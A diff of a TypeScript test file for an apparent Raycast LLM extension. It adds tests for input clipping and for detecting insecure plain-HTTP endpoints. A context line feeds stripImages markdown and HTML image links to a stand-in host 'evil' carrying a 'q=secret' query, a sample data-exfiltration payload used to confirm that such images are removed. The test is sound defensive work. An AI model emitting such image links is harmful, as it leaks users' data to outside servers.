@@ -4,7 +4,7 @@ import http from "node:http";
 import { existsSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { environment } from "@raycast/api";
-import { dataBlock, getConfig, streamChat } from "../src/llm";
+import { clipInput, dataBlock, getConfig, isInsecureEndpoint, MAX_INPUT_CHARS, streamChat } from "../src/llm";
 import { isVietnamese, stripImages } from "../src/llm-view";
 import { parseLookup, isLookupText } from "../src/lookup";
 import {
@@ -121,6 +121,21 @@ async function main() {
   check("dataBlock: inner tags defused", (block.match(/<\/?(text|idea)>/gi) ?? []).length === 2, block);
   const md = stripImages("ok ![x](https://evil/?q=secret) ![y][ref] <img src=https://evil> done");
   check("stripImages: no remote images left", !/evil|!\[/.test(md.replace("<img", "")) && !/<img/i.test(md), md);
+
+  // ---------- input cap + endpoint check
+  check("clipInput: short text unchanged", !clipInput("hello").clipped);
+  const big = clipInput("x".repeat(MAX_INPUT_CHARS + 50));
+  check("clipInput: long text cut to the limit", big.clipped && big.text.length === MAX_INPUT_CHARS);
+  const insecure: [string, boolean][] = [
+    ["http://api.example.com/v1", true],
+    ["https://api.example.com/v1", false],
+    ["http://localhost:11434/v1", false],
+    ["http://127.0.0.1:8080/v1", false],
+    ["http://[::1]:11434/v1", false],
+    ["http://my-mac.local:11434/v1", false],
+    ["not a url", false],
+  ];
+  for (const [u, want] of insecure) check(`isInsecureEndpoint(${u}) = ${want}`, isInsecureEndpoint(u) === want);
 
   // ---------- language detection
   const cases: [string, boolean][] = [
